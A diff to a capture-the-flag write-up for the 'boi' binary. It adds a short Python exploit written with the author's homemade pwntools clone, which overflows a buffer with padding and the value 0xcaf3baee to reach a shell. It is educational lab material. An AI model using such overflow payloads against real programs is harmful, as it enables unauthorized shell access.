@@ -108,6 +108,18 @@ We can execute this in the terminal:
 `\x` : allows to give as input the literal hex values.
 `cat` : After the `printf` command `cat` is then ran. It waits for input and return that on stdout. Without encountering EOF (if you press Ctrl+d) it doesn't stop.
 
+FINALLY: I managed to implement some pwntools features into my own mypwn (pwntools wannabe clone). It sucks for now, but i can already do this :
+```python
+from mypwn import *
+
+p = Process("./boi")
+payload = b"A"*20 + p32(0xcaf3baee)
+p.send(payload)
+
+p.interactive()
+```
+Every function and class was written by me. And it worked! Doing this in python was quite complex, considering this was my first project. I had to deal with several Exceptions and keep trying, but it's always fun writing your own tools!
+
 ## Exploit script
 ## Flag
 I think the main goal here was just triggering `/bin/bash` execution.
